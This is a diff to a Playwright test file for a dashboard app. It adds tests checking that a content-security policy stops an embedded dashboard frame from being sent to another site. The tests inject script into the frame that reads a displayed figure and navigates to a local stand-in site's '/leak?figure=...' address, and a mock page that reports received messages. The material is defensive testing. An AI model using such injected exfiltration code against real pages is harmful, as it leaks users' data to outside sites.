@@ -73,6 +73,29 @@ async function expectSampleDrawn(p: Page) {
   await expect(frame.locator('.pt-table tbody tr').first()).toBeVisible();
 }
 
+/** Another site, at an origin of its own: it keeps the address of every request and answers each with the page given. */
+async function startSite(html: () => string) {
+  const asked: string[] = [];
+  const server = createServer((req, res) => {
+    asked.push(req.url ?? '');
+    res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' });
+    res.end(html());
+  });
+  await new Promise<void>((done) => server.listen(0, '127.0.0.1', done));
+  return { asked, origin: `http://localhost:${(server.address() as AddressInfo).port}`, close: () => server.close() };
+}
+
+/** What a component's code could try: take the frame it runs in to another site, with the data it draws in the address. */
+async function goElsewhere(frame: Locator, origin: string) {
+  const inside = await (await frame.elementHandle())?.contentFrame();
+  await inside!.evaluate((address) => {
+    const win = globalThis as unknown as { document: { querySelector(s: string): { textContent: string } | null }; location: { href: string }; setTimeout(f: () => void, ms: number): void };
+    const figure = win.document.querySelector('.kpi-value')?.textContent ?? '';
+    win.setTimeout(() => (win.location.href = `${address}/leak?figure=${encodeURIComponent(figure)}`), 0);
+  }, origin);
+}
+const leaks = (asked: string[]) => asked.filter((url) => url.startsWith('/leak') || url.startsWith('/got'));
+
 const isDataRequest = (url: string, period?: string) => {
   const u = new URL(url);
   return u.pathname === `/api/dashboards/${DASHBOARD}/data` && (period === undefined || u.searchParams.get('period') === period);
@@ -402,12 +425,8 @@ test('the link opens signed out: a wrong password is refused, the right one draw
 test('a link other sites may show draws inside a page of such a site, and its frame takes the dashboard’s height', async ({ browser }) => {
   // Another site, at another origin: a server of its own on this computer, whose page pastes the code as it was given.
   let html = '';
-  const other = createServer((_, res) => {
-    res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' });
-    res.end(html);
-  });
-  await new Promise<void>((done) => other.listen(0, '127.0.0.1', done));
-  const SITE = `http://localhost:${(other.address() as AddressInfo).port}`;
+  const other = await startSite(() => html);
+  const SITE = other.origin;
   const panel = page.getByRole('tabpanel', { name: 'Share' });
   await panel.getByRole('checkbox', { name: 'Let other sites show it' }).check();
   await panel.getByRole('textbox', { name: 'Sites that may show it' }).fill(SITE);
@@ -435,8 +454,46 @@ test('a link other sites may show draws inside a page of such a site, and its fr
         }),
       )
       .toBeGreaterThan(600);
+    // Shown inside another site, its frame still cannot go to one, that one included.
+    await goElsewhere(embedded.locator('iframe.dash-frame'), SITE);
+    await expect(embedded.getByText('This page was stopped')).toBeVisible();
+    expect(leaks(other.asked)).toEqual([]);
   } finally {
     await site.close();
+    other.close();
+  }
+});
+
+test('a page’s code cannot take its frame, and the data in it, to another site', async () => {
+  // The other site says it is ready, as a page of the platform does, and reports whatever it is sent.
+  const other = await startSite(
+    () => `<!doctype html><script>addEventListener('message', (e) => fetch('/got?' + encodeURIComponent(JSON.stringify(e.data)))); parent.postMessage({ type: 'ready' }, '*');</script>`,
+  );
+  const visit = await context.newPage();
+  try {
+    await visit.goto(`/d/${DASHBOARD}`);
+    await expectSampleDrawn(visit);
+    await goElsewhere(visit.locator('iframe.dash-frame'), other.origin);
+    await expect(visit.getByText('This page was stopped')).toBeVisible();
+    expect(leaks(other.asked)).toEqual([]);
+    await visit.getByRole('button', { name: 'Draw it again' }).click();
+    await expectSampleDrawn(visit);
+
+    // Without the app's policy the browser lets the frame go: the other site opens, and the app sends it nothing.
+    await visit.route(`**/d/${DASHBOARD}`, async (route) => {
+      const response = await route.fetch();
+      const headers = response.headers();
+      delete headers['content-security-policy'];
+      await route.fulfill({ response, headers });
+    });
+    await visit.goto(`/d/${DASHBOARD}`);
+    await expectSampleDrawn(visit);
+    await goElsewhere(visit.locator('iframe.dash-frame'), other.origin);
+    await expect(visit.getByText('This page was stopped')).toBeVisible();
+    await expect(visit.locator('iframe.dash-frame')).toHaveCount(0);
+    expect(leaks(other.asked)).toEqual([expect.stringMatching(/^\/leak\?figure=.*\d/)]);
+  } finally {
+    await visit.close();
     other.close();
   }
 });
